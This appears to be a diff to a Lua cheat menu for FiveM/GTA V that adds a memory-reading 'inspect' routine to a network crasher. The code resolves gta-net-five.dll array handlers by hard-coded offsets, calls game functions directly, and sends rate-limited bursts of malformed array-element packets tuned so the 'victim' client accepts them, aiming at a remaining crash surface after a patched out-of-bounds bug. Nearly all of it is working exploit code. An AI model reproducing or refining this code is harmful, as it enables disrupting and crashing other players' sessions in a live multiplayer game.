@@ -54263,15 +54263,37 @@ Menu.__vgd_installCrasher = installCrasher
 --   u16 byteSize
 --   u8  body[byteSize]
 --
--- The live b3889 handler receive path at gta-net-five.dll+0x180048DE0 compares
--- the element index against handler+0xF8 (max slots), while the sender loop
--- at +0x180049240 iterates handler+0xF6 (current count). The mismatch is the
--- target: raw packets carry a slot index inside 0..49 with an invalid body.
+-- b3889 receive handler (gta-net-five.dll+0x180048DE0, parser at
+-- +0x180048970): the packet after the hash is
+--   u8 handler, u16 ownerNetId, u32 index, u32 size, body[size]
+-- size is 0..128 and index is rejected when it is not below handler+0xF8
+-- (m_numElementsInUse, one byte). That closes the old b3258 element-index
+-- crasher (citizenfx#4139, OOB in ExtractDataForSerialising): the remaining
+-- surface is the element body content. The sender loop at +0x180049240 walks
+-- handler+0xF6 (m_count, u16), calls IsElementEmpty and WriteElement, and
+-- sends the nine-byte frame above.
+--
+-- Handler layout on b3889: m_count u16 at +0xF6, m_numElementsInUse u8 at
+-- +0xF8, m_elementSize u8 at +0xF9, m_array u64 at +0x108. Virtual calls go
+-- through [handler] (vtable) + delta + slot offset, where delta is read from
+-- gta-net-five+0x1A15B0 (8 on builds >= 2060, 0 before): IsElementEmpty 344,
+-- WriteElement 432, ReadElement 440, GetCurrentElementSizeInBits 456.
+-- WriteElement takes the game's 0x20-byte datBitBuffer: +0x00 data pointer,
+-- +0x08 bit offset, +0x0C bit capacity, +0x14 bits written, +0x1C read flag
+-- (0 for the sender's write buffer, 1 for the receive buffer).
+--
+-- NETC.inspect is read-only: it resolves the live handler, logs its fields,
+-- asks IsElementEmpty per slot and serialises the first non-empty elements
+-- with WriteElement into a private 0x400 scratch buffer so the real element
+-- body and raw element object can be read back as hex. It never writes game
+-- state and never installs a hook. NETC.start runs it before a burst and
+-- clamps the element range to the live m_numElementsInUse, so packets the
+-- victim would drop are not sent.
 --
 -- The direct burst path in NETC.start uses the same sender and format, one
--- packet per 16 ms, capped at 70 per rolling second, 7 profiles x 50 elements
--- = 350 packets. The singleton is resolved from the global fast path or a
--- bounded PE writable-section pointer scan and accepted only if the object's
+-- packet per 16 ms, capped at 70 per rolling second, 7 profiles x live slots
+-- (at most 50) packets. The singleton is resolved from the global fast path or
+-- a bounded PE writable-section pointer scan and accepted only if the object's
 -- first qword is the ??_7NetLibrary vtable and both +0x20 and +0x28 are
 -- non-null. b3889 exports: SendReliablePacket 0x4C3A0, vtable 0x96B18;
 -- prologue is unchanged. No native, no entity, no event, no resource
@@ -54296,6 +54318,33 @@ local NETC = (function()
     -- b3889 prologue: push rdi; push r14; push r15; sub rsp,0x40. Same bytes
     -- as b3751; a moved RVA on another build still fails closed.
     local SEND_PROLOGUE = { 0x40, 0x57, 0x41, 0x56, 0x41, 0x57, 0x48, 0x83, 0xEC, 0x40 }
+
+    -- gta-net-five handler layout (receive 0x180048DE0, sender 0x180049240).
+    local GN_MANAGER_PTR_RVA = 0x1A15C0
+    local GN_GETTER_RVA = 0x103438
+    local GN_DELTA_RVA = 0x1A15B0
+    local HN_COUNT = 0xF6
+    local HN_USE = 0xF8
+    local HN_SIZE = 0xF9
+    local HN_ARRAY = 0x108
+    local VT_IS_EMPTY = 344
+    local VT_WRITE_ELEMENT = 432
+    local VT_GET_BITS = 456
+    local BB_SIZE = 0x20
+    local BB_SCRATCH = 0x400
+    local BB_CURBIT = 0x14
+    local PROBE_SCAN_MAX = 50
+    local PROBE_HEX_MAX = 3
+    local PROBE_MAX_BYTES = 128
+    local PROBE_RAW_BYTES = 0x40
+    local GTA_MODULE_NAMES = {
+        "GTAProcess.exe",
+        "FiveM_b3889_GTAProcess.exe",
+        "FiveM_b3751_GTAProcess.exe",
+        "gtaprocess.exe",
+        "fivem_b3889_gtaprocess.exe",
+        "fivem_b3751_gtaprocess.exe",
+    }
 
     local PROFILES = {
         { size = 1, fill = 0x00 },
@@ -54350,6 +54399,10 @@ local NETC = (function()
     -- patch in net.dll and is the highest-risk change in this lane. Keep it
     -- off by default; a controlled test can set VGD_ALLOW_NET_HOOK = true.
     NETC.allowHook = false
+    NETC.probeBuf = nil
+    NETC.scratchBuf = nil
+    NETC.gtaBase = nil
+    NETC.gtaSize = nil
 
     local function mem()
         local api = rawget(_G, "Susano")
@@ -54586,6 +54639,17 @@ local NETC = (function()
             O.log("net: no instance")
             return false
         end
+        local info = NETC.inspect(index, true)
+        if not info then
+            O.log("net: arr%d handler not ready", index)
+            return false
+        end
+        local elemLimit = info.limit or 0
+        if elemLimit < 1 then
+            O.log("net: arr%d no live element slots", index)
+            return false
+        end
+        if elemLimit > MAX_ELEM + 1 then elemLimit = MAX_ELEM + 1 end
 
         NETC.runId = (NETC.runId or 0) + 1
         local runId = NETC.runId
@@ -54603,7 +54667,7 @@ local NETC = (function()
             for p = 1, #PROFILES do
                 if NETC.runId ~= runId then aborted = "stopped" break end
                 local profile = PROFILES[p]
-                for elem = 0, MAX_ELEM do
+                for elem = 0, elemLimit - 1 do
                     if NETC.runId ~= runId then aborted = "stopped" break end
                     local tick = GetGameTimer()
                     if tick > deadline then aborted = "timeout" break end
@@ -54699,43 +54763,230 @@ local NETC = (function()
         end
     end
 
-    function NETC.probe(index)
+    local function read_hex(addr, count)
+        local out = {}
+        for i = 0, count - 1 do
+            local b = read_u8(addr + i)
+            if type(b) ~= "number" then return nil end
+            out[#out + 1] = string.format("%02x", b & 0xFF)
+        end
+        return table.concat(out)
+    end
+
+    -- Mirrors the 0x20-byte datBitBuffer the game sender builds at
+    -- 0x180049240: data pointer, bit offset, bit capacity, bits written, flag.
+    local function write_bitbuf(addr, dataPtr, bitCap)
         local m = mem()
-        if not m or type(m.Module) ~= "function" then
-            O.log("net: probe unavailable")
-            return false
+        if not m or type(m.WriteBytes) ~= "function" then return false end
+        local bytes = {}
+        for i = 1, BB_SIZE do bytes[i] = 0 end
+        local p = dataPtr
+        for i = 1, 8 do
+            bytes[i] = p & 0xFF
+            p = p >> 8
+        end
+        bytes[13] = bitCap & 0xFF
+        bytes[14] = (bitCap >> 8) & 0xFF
+        bytes[15] = (bitCap >> 16) & 0xFF
+        bytes[16] = (bitCap >> 24) & 0xFF
+        local ok, res = pcall(m.WriteBytes, addr, bytes)
+        return ok and res ~= false
+    end
+
+    local function gta_range()
+        if NETC.gtaBase and NETC.gtaSize then
+            return NETC.gtaBase, NETC.gtaSize
+        end
+        local m = mem()
+        if not m or type(m.Module) ~= "function" then return nil end
+        for i = 1, #GTA_MODULE_NAMES do
+            local ok, base = pcall(m.Module, GTA_MODULE_NAMES[i])
+            if ok and type(base) == "number" and base ~= 0 and valid(base) then
+                local size = 0
+                local e = read_u32(base + 0x3C)
+                if type(e) == "number" and e >= 0x40 and e <= 0x1000 then
+                    size = read_u32(base + e + 24 + 56)
+                end
+                if type(size) ~= "number" or size < 0x100000 or size > 0x8000000 then
+                    size = 0x8000000
+                end
+                NETC.gtaBase = base
+                NETC.gtaSize = size
+                return base, size
+            end
+        end
+        return nil
+    end
+
+    local function resolve_handler(index)
+        local m = mem()
+        if not m or type(m.Module) ~= "function" or type(m.Call) ~= "function" then
+            return nil
         end
         local okg, gbase = pcall(m.Module, "gta-net-five.dll")
-        if not okg or type(gbase) ~= "number" or gbase == 0 then
-            O.log("net: probe no gta-net")
-            return false
-        end
-        local mgr = read_u64(gbase + 0x1A15C0)
-        local ctx = type(mgr) == "number" and mgr ~= 0 and read_u64(mgr) or nil
-        local getter = read_u64(gbase + 0x103438)
-        O.log("net: probe arr%d mgr=%x ctx=%x get=%x",
-            index, mgr or 0, ctx or 0, getter or 0)
-        if type(mgr) ~= "number" or mgr == 0 or not valid(mgr)
-            or type(ctx) ~= "number" or ctx == 0 or not valid(ctx)
-            or type(getter) ~= "number" or getter == 0 or not valid(getter) then
-            O.log("net: probe manager invalid")
-            return false
-        end
-        if type(m.Call) ~= "function" then
-            O.log("net: probe call unavailable")
-            return false
-        end
+        if not okg or type(gbase) ~= "number" or gbase == 0 then return nil end
+        local mgr = read_u64(gbase + GN_MANAGER_PTR_RVA)
+        if type(mgr) ~= "number" or mgr == 0 or not valid(mgr) then return nil end
+        local ctx = read_u64(mgr)
+        local getter = read_u64(gbase + GN_GETTER_RVA)
+        if type(ctx) ~= "number" or ctx == 0 or not valid(ctx) then return nil end
+        if type(getter) ~= "number" or getter == 0 or not valid(getter) then return nil end
+        local delta = read_u64(gbase + GN_DELTA_RVA)
+        if delta ~= 0 and delta ~= 8 then return nil end
         local okh, handler = pcall(m.Call, getter, "p:pii", ctx, index, 0)
         if not okh or type(handler) ~= "number" or handler == 0 or not valid(handler) then
-            O.log("net: probe no handler")
-            return false
+            return nil
         end
         local vt = read_u64(handler)
-        local count = read_u16(handler + 0xF6)
-        local max = read_u8(handler + 0xF8)
-        O.log("net: probe arr%d handler=%x vt=%x count=%d max=%d",
-            index, handler, vt or 0, count or 0, max or 0)
+        if type(vt) ~= "number" or vt == 0 or not valid(vt) then return nil end
+        return { gbase = gbase, handler = handler, vt = vt, delta = delta }
+    end
+
+    local function function_ptr(info, off)
+        local ptr = read_u64(info.vt + info.delta + off)
+        if type(ptr) ~= "number" or ptr == 0 then return nil end
+        local base, size = gta_range()
+        if base and size then
+            if ptr < base or ptr >= base + size then return nil end
+        elseif not valid(ptr) then
+            return nil
+        end
+        return ptr
+    end
+
+    local function ensure_probe_buffers()
+        local m = mem()
+        if not m or type(m.Alloc) ~= "function" then return false end
+        if type(NETC.probeBuf) ~= "number" or NETC.probeBuf == 0
+            or not valid(NETC.probeBuf) then
+            local ok, ptr = pcall(m.Alloc, BB_SIZE)
+            if not ok or type(ptr) ~= "number" or ptr == 0 then return false end
+            NETC.probeBuf = ptr
+        end
+        if type(NETC.scratchBuf) ~= "number" or NETC.scratchBuf == 0
+            or not valid(NETC.scratchBuf) then
+            local ok, ptr = pcall(m.Alloc, BB_SCRATCH)
+            if not ok or type(ptr) ~= "number" or ptr == 0 then return false end
+            NETC.scratchBuf = ptr
+        end
         return true
+    end
+
+    function NETC.inspect(index, verbose)
+        if index ~= 4 and index ~= 7 then
+            O.log("net: invalid lane")
+            return nil
+        end
+        local m = mem()
+        if not m or type(m.Call) ~= "function" then
+            O.log("net: probe unavailable")
+            return nil
+        end
+        local info = resolve_handler(index)
+        if not info then
+            O.log("net: probe arr%d no handler", index)
+            return nil
+        end
+        local handler = info.handler
+        local count = read_u16(handler + HN_COUNT)
+        local use = read_u8(handler + HN_USE)
+        local elemSize = read_u8(handler + HN_SIZE)
+        local arr = read_u64(handler + HN_ARRAY)
+        local sEmpty = function_ptr(info, VT_IS_EMPTY)
+        local sWrite = function_ptr(info, VT_WRITE_ELEMENT)
+        local sBits = function_ptr(info, VT_GET_BITS)
+        O.log("net: arr%d h=%x vt=%x d=%d c=%d u=%d es=%d arr=%x s=%x/%x/%x",
+            index, handler, info.vt, info.delta,
+            count or 0, use or 0, elemSize or 0, arr or 0,
+            sEmpty or 0, sWrite or 0, sBits or 0)
+        if type(count) ~= "number" or type(use) ~= "number"
+            or type(elemSize) ~= "number" then
+            O.log("net: arr%d header unreadable", index)
+            return nil
+        end
+        if count > PROBE_SCAN_MAX then count = PROBE_SCAN_MAX end
+        if use > count then use = count end
+        local out = {
+            index = index, handler = handler, vt = info.vt, delta = info.delta,
+            count = count, use = use, elemSize = elemSize, array = arr,
+            limit = use,
+        }
+        if not verbose then return out end
+        if not sEmpty or not sWrite then
+            O.log("net: arr%d vtable slot missing", index)
+            return out
+        end
+        if not ensure_probe_buffers() then
+            O.log("net: arr%d scratch alloc failed", index)
+            return out
+        end
+        local arrOk = type(arr) == "number" and arr ~= 0 and valid(arr)
+        if arrOk then
+            local ptrs = {}
+            for i = 0, 2 do
+                local p = read_u64(arr + i * 8)
+                ptrs[#ptrs + 1] = string.format("%x", type(p) == "number" and p or 0)
+            end
+            O.log("net: arr%d ptrs=%s", index, table.concat(ptrs, ","))
+        end
+        local nonEmpty = 0
+        local dumped = 0
+        local callErrors = 0
+        for elem = 0, use - 1 do
+            local okE, raw = pcall(m.Call, sEmpty, "i:pi", handler, elem)
+            local isEmpty = true
+            if not okE then
+                callErrors = callErrors + 1
+            elseif type(raw) == "boolean" then
+                isEmpty = raw
+            elseif type(raw) == "number" then
+                isEmpty = (raw & 0xFF) ~= 0
+            end
+            if not isEmpty then
+                nonEmpty = nonEmpty + 1
+                if dumped < PROBE_HEX_MAX then
+                    dumped = dumped + 1
+                    local obj = arrOk and read_u64(arr + elem * 8) or nil
+                    local bits = -1
+                    if sBits then
+                        local okB, b = pcall(m.Call, sBits, "i:pi", handler, elem)
+                        if okB and type(b) == "number" then bits = b & 0xFFFFFFFF end
+                    end
+                    local writeBits = -1
+                    local bodyHex = nil
+                    if write_bitbuf(NETC.probeBuf, NETC.scratchBuf, 8 * PROBE_MAX_BYTES) then
+                        local okW = pcall(m.Call, sWrite,
+                            "v:ppip", handler, NETC.probeBuf, elem, 0)
+                        if okW then
+                            local cur = read_u32(NETC.probeBuf + BB_CURBIT)
+                            if type(cur) == "number" then
+                                writeBits = cur & 0xFFFFFFFF
+                                local nbytes = (writeBits >> 3) + 1
+                                if nbytes < 1 then nbytes = 1 end
+                                if nbytes > PROBE_MAX_BYTES then nbytes = PROBE_MAX_BYTES end
+                                bodyHex = read_hex(NETC.scratchBuf, nbytes)
+                            end
+                        end
+                    end
+                    O.log("net: arr%d e%d obj=%x gb=%d wb=%d body=%s",
+                        index, elem, obj or 0, bits, writeBits, bodyHex or "-")
+                    if type(obj) == "number" and obj ~= 0 and valid(obj) then
+                        local objHex = read_hex(obj, PROBE_RAW_BYTES)
+                        if objHex then
+                            O.log("net: arr%d e%d raw=%s", index, elem, objHex)
+                        end
+                    end
+                end
+            end
+        end
+        O.log("net: arr%d done use=%d nonempty=%d err=%d",
+            index, use, nonEmpty, callErrors)
+        out.nonEmpty = nonEmpty
+        return out
+    end
+
+    function NETC.probe(index)
+        return NETC.inspect(index, true) ~= nil
     end
 
     local function mutate_packet(get, set)
@@ -54966,6 +55217,7 @@ Menu.__vgd_netArrayA = function() return NETC.fire(4) end
 Menu.__vgd_netArrayB = function() return NETC.fire(7) end
 Menu.__vgd_netArrayStop = function() return NETC.stop() end
 Menu.__vgd_netProbe = function(index) return NETC.probe(index or 4) end
+Menu.__vgd_netInspect = function(index) return NETC.inspect(index or 4, true) ~= nil end
 
 -- ---------------------------------------------------------------------------
 -- EXPLOIT > GROUND (ROW CLEANUP)
